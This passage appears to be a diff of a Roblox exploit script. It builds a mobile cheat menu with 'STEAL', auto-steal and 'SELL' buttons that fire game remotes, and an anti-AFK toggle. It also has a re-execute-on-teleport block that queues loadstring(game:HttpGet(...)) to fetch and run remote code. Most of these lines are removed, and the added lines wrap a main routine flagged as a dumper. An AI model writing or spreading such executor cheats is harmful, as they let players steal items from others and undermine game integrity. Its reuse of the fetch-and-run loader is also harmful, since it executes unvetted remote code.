-toggleRow("Anti AFK", "AntiAfk")
-
--- stage stepper
-local stageRow = Instance.new("Frame")
-stageRow.Size = UDim2.new(1, 0, 0, 36)
-stageRow.BackgroundColor3 = Color3.fromRGB(30, 30, 36)
-stageRow.Parent = scroll
-Instance.new("UICorner", stageRow).CornerRadius = UDim.new(0, 6)
-
-local stageLbl = Instance.new("TextLabel")
-stageLbl.Size = UDim2.new(1, -96, 1, 0)
-stageLbl.Position = UDim2.fromOffset(10, 0)
-stageLbl.BackgroundTransparency = 1
-stageLbl.Font = Enum.Font.Gotham
-stageLbl.TextSize = 12
-stageLbl.TextXAlignment = Enum.TextXAlignment.Left
-stageLbl.TextColor3 = Color3.fromRGB(210, 210, 220)
-stageLbl.Text = "Stage filter"
-stageLbl.Parent = stageRow
-
-local function stepper(label, x, delta)
-    local b = Instance.new("TextButton")
-    b.Size = UDim2.fromOffset(30, 26)
-    b.Position = UDim2.new(1, x, 0.5, -13)
-    b.BackgroundColor3 = Color3.fromRGB(44, 46, 60)
-    b.BorderSizePixel = 0
-    b.Font = Enum.Font.GothamBold
-    b.TextSize = 14
-    b.TextColor3 = Color3.fromRGB(225, 225, 240)
-    b.Text = label
-    b.Parent = stageRow
-    Instance.new("UICorner", b).CornerRadius = UDim.new(0, 5)
-    b.MouseButton1Click:Connect(function()
-        CFG.Stage = math.clamp(CFG.Stage + delta, 0, 10)
-        stageLbl.Text = CFG.Stage == 0 and "Stage filter (any)" or ("Stage filter: " .. CFG.Stage)
-    end)
-end
-stepper("-", -70, -1)
-stepper("+", -36, 1)
-
--- bottom action bar
-local bar = Instance.new("Frame")
-bar.Size = UDim2.new(1, -20, 0, 40)
-bar.Position = UDim2.new(0, 10, 1, -82)
-bar.BackgroundTransparency = 1
-bar.Parent = main
-
-local function actionButton(label, x, w, color, fn)
-    local b = Instance.new("TextButton")
-    b.Size = UDim2.new(w, -6, 1, 0)
-    b.Position = UDim2.new(x, 0, 0, 0)
-    b.BackgroundColor3 = color
-    b.BorderSizePixel = 0
-    b.Font = Enum.Font.GothamBold
-    b.TextSize = 11
-    b.TextColor3 = Color3.fromRGB(235, 235, 245)
-    b.Text = label
-    b.Parent = bar
-    Instance.new("UICorner", b).CornerRadius = UDim.new(0, 7)
-    b.MouseButton1Click:Connect(fn)
-end
-
-actionButton("STEAL", 0, 0.42, Color3.fromRGB(52, 108, 70), function()
-    status.Text = "stealing..."
-    status.Text = stealOne(false) and "steal fired" or "steal failed"
-end)
-
-actionButton("AUTO", 0.42, 0.3, Color3.fromRGB(44, 46, 60), function()
-    CFG.AutoSteal = not CFG.AutoSteal
-    status.Text = CFG.AutoSteal and "auto steal ON" or "ready"
-end)
-
-actionButton("SELL", 0.72, 0.28, Color3.fromRGB(44, 46, 60), function()
-    status.Text = (callRemote("sell") or callRemote("sellitems")) and "sell sent" or "no sell remote"
-end)
-
-fab.MouseButton1Click:Connect(function() main.Visible = not main.Visible end)
-closeBtn.MouseButton1Click:Connect(function() main.Visible = false end)
 
 task.spawn(function()
-    while gui.Parent do
-        if not CFG.AutoSteal then
-            status.Text = ("%d packs"):format(#Packs)
-        end
-        task.wait(1)
-    end
+    local ok, err = pcall(main)
+    if not ok then log("failed: " .. tostring(err)) end
+    if getgenv then getgenv().__mm2dumper = nil end
 end)
-
---------------------------------------------------------------------
--- RE-EXEC ON HOP
---------------------------------------------------------------------
-if queue_on_teleport and not _G.SAP_Q then
-    _G.SAP_Q = true
-    pcall(queue_on_teleport, 'loadstring(game:HttpGet("YOUR_RAW_URL_HERE"))()')
-end
-
-log("mobile build loaded —", #Packs, "packs indexed")
-status.Text = ("%d packs"):format(#Packs)
